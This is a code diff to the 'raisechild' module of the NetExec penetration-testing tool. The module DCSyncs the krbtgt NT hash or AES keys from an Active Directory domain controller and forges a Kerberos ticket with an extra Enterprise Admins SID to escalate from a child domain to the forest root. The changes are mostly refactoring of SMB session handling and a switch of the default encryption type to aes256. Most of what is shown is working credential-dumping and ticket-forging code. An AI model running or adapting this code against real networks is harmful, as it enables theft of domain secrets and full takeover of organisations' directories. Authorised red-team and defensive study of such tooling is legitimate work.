@@ -2,7 +2,6 @@ import os
 import datetime
 import re
 from contextlib import suppress
-from impacket.smbconnection import SMBConnection
 from impacket.examples.secretsdump import RemoteOperations, NTDSHashes
 from impacket.dcerpc.v5.drsuapi import DCERPCSessionError
 from calendar import timegm
@@ -20,6 +19,7 @@ from impacket.dcerpc.v5.samr import GROUP_MEMBERSHIP, SE_GROUP_MANDATORY, SE_GRO
 from impacket.dcerpc.v5.dtypes import SID, RPC_SID, NULL
 from nxc.parsers.ldap_results import parse_result_attributes
 from nxc.helpers.misc import CATEGORY
+from nxc.helpers.smb import get_smb_connection
 
 # Encryption type configurations: enctype, checksum, signature size, session key size
 ETYPE_CONFIG = {
@@ -49,7 +49,7 @@ class NXCModule:
         self.krbtgt_hash = ""
         self.aes128_key = ""
         self.aes256_key = ""
-        self.etype = "rc4"
+        self.etype = "aes256"
 
     def options(self, context, module_options):
         """
@@ -59,7 +59,7 @@ class NXCModule:
         USER        Target username to forge the ticket for (default: Administrator)
         USER_ID     RID used as the user ID in the PAC (default: 500)
         RID         RID used for the extra SID (default: 519 = Enterprise Admins)
-        ETYPE       Encryption type for the ticket: rc4, aes128, aes256 (default: rc4)
+        ETYPE       Encryption type for the ticket: rc4, aes128, aes256 (default: aes256)
 
         Examples:
         netexec ldap <ip> -u <username> -p <password> -M raisechild -o USER=DC01$
@@ -69,7 +69,7 @@ class NXCModule:
         """
         self.context = context
         self.module_options = module_options
-        self.etype = module_options.get("ETYPE", "rc4").lower()
+        self.etype = module_options.get("ETYPE", "aes256").lower()
 
     def on_admin_login(self, context, connection):
         self.context = context
@@ -133,32 +133,6 @@ class NXCModule:
         else:
             self.context.log.fail("Could not retrieve child domain SID from connection.")
 
-    def _get_smb_session(self, ldap_conn):
-        smb = SMBConnection(
-            remoteName=ldap_conn.hostname,
-            remoteHost=ldap_conn.host,
-            sess_port=445,
-        )
-
-        if ldap_conn.kerberos:
-            smb.kerberosLogin(
-                user=ldap_conn.username,
-                password=ldap_conn.password,
-                domain=ldap_conn.domain,
-                lmhash=ldap_conn.lmhash,
-                nthash=ldap_conn.nthash,
-                aesKey=ldap_conn.aesKey,
-                kdcHost=ldap_conn.kdcHost,
-                useCache=ldap_conn.use_kcache,
-            )
-        elif ldap_conn.nthash or ldap_conn.lmhash:
-            # NTLM pass-the-hash
-            smb.login(ldap_conn.username, "", ldap_conn.domain, lmhash=ldap_conn.lmhash, nthash=ldap_conn.nthash)
-        else:
-            # NTLM with cleartext password
-            smb.login(ldap_conn.username, ldap_conn.password, ldap_conn.domain)
-        return smb
-
     def _get_domain_netbios(self, ldap_conn):
         resp = ldap_conn.search(
             baseDN=f"CN=Partitions,{ldap_conn.configuration_context}",
@@ -170,45 +144,41 @@ class NXCModule:
 
     def _dcsync_krbtgt(self, smb_conn, ldap_conn):
         try:
-            rop = RemoteOperations(
-                smb_conn,
-                doKerberos=ldap_conn.kerberos,
-                kdcHost=ldap_conn.kdcHost,
-            )
-            rop.enableRegistry()
-            boot_key = rop.getBootKey()
+            with RemoteOperations(smb_conn, doKerberos=ldap_conn.kerberos, kdcHost=ldap_conn.kdcHost) as rop:
+                rop.enableRegistry()
+                boot_key = rop.getBootKey()
 
-            domain_netbios = self._get_domain_netbios(ldap_conn)
-            target_user = f"{domain_netbios}/krbtgt"
+                domain_netbios = self._get_domain_netbios(ldap_conn)
+                target_user = f"{domain_netbios}/krbtgt"
 
-            def grab_hash(secret_type, secret):
-                if secret_type == NTDSHashes.SECRET_TYPE.NTDS:
-                    self.krbtgt_hash = secret
-                elif secret_type == NTDSHashes.SECRET_TYPE.NTDS_KERBEROS:
-                    if "aes256-cts-hmac-sha1-96" in secret.lower():
-                        self.aes256_key = secret.split(":")[-1]
-                    elif "aes128-cts-hmac-sha1-96" in secret.lower():
-                        self.aes128_key = secret.split(":")[-1]
+                def grab_hash(secret_type, secret):
+                    if secret_type == NTDSHashes.SECRET_TYPE.NTDS:
+                        self.krbtgt_hash = secret
+                    elif secret_type == NTDSHashes.SECRET_TYPE.NTDS_KERBEROS:
+                        if "aes256-cts-hmac-sha1-96" in secret.lower():
+                            self.aes256_key = secret.split(":")[-1]
+                        elif "aes128-cts-hmac-sha1-96" in secret.lower():
+                            self.aes128_key = secret.split(":")[-1]
 
-            ntds = NTDSHashes(
-                None,
-                boot_key,
-                isRemote=True,
-                noLMHash=True,
-                remoteOps=rop,
-                justNTLM=self.etype == "rc4",
-                justUser=target_user,
-                printUserStatus=False,
-                perSecretCallback=grab_hash,
-            )
-            ntds.dump()
+                ntds = NTDSHashes(
+                    None,
+                    boot_key,
+                    isRemote=True,
+                    noLMHash=True,
+                    remoteOps=rop,
+                    justNTLM=self.etype == "rc4",
+                    justUser=target_user,
+                    printUserStatus=False,
+                    perSecretCallback=grab_hash,
+                )
+                ntds.dump()
 
-            secret = {"rc4": self.krbtgt_hash, "aes128": self.aes128_key, "aes256": self.aes256_key}.get(self.etype)
-            label = "hash" if self.etype == "rc4" else f"{self.etype.upper()} key"
-            if secret:
-                self.context.log.highlight(f"krbtgt {label}: {secret}")
-            else:
-                self.context.log.fail(f"DCSync completed - krbtgt {label} not found!")
+                secret = {"rc4": self.krbtgt_hash, "aes128": self.aes128_key, "aes256": self.aes256_key}.get(self.etype)
+                label = "hash" if self.etype == "rc4" else f"{self.etype.upper()} key"
+                if secret:
+                    self.context.log.highlight(f"krbtgt {label}: {secret}")
+                else:
+                    self.context.log.fail(f"DCSync completed - krbtgt {label} not found!")
         except DCERPCSessionError as e:
             self.context.log.fail(f"RPC DRSUAPI error: {e}")
         except Exception as e:
@@ -218,18 +188,17 @@ class NXCModule:
                 if ntds:
                     ntds.finish()
             with suppress(Exception):
-                if rop:
-                    rop.finish()
-            with suppress(Exception):
                 smb_conn.logoff()
 
     def get_krbtgt_hash(self, connection):
         try:
-            smb_conn = self._get_smb_session(connection)
-            self._dcsync_krbtgt(smb_conn, connection)
+            smb_conn = get_smb_connection(self.context, connection)
         except Exception as e:
             self.context.log.fail(f"Error during DCSync: {e}")
             return
+        if not smb_conn:
+            return
+        self._dcsync_krbtgt(smb_conn, connection)
 
         if (self.etype == "rc4" and self.krbtgt_hash) or (self.etype == "aes128" and self.aes128_key) or (self.etype == "aes256" and self.aes256_key):
             try:
@@ -300,7 +269,7 @@ class NXCModule:
     def _createBasicValidationInfo(self, username: str, domain: str, domain_sid: str, groups: list[int], user_rid: int) -> VALIDATION_INFO:
         kerbdata = KERB_VALIDATION_INFO()
 
-        now_utc = datetime.datetime.now(datetime.timezone.utc)
+        now_utc = datetime.datetime.now(datetime.UTC)
         now_unix = timegm(now_utc.timetuple())
         now_filetime = self._getFileTime(now_unix)
 
@@ -451,7 +420,7 @@ class NXCModule:
         pac_infos[PAC_LOGON_INFO] = validation_info.getData() + validation_info.getDataReferents()
 
     def _buildEncParts(self, as_rep: AS_REP, domain: str, username: str, duration_hours: int, enctype_value: int, pac_infos: dict, key_size: int) -> tuple[EncASRepPart, EncTicketPart, dict]:
-        now_utc = datetime.datetime.now(datetime.timezone.utc)
+        now_utc = datetime.datetime.now(datetime.UTC)
         end_utc = now_utc + datetime.timedelta(hours=duration_hours)
 
         enc_ticket_part = EncTicketPart()
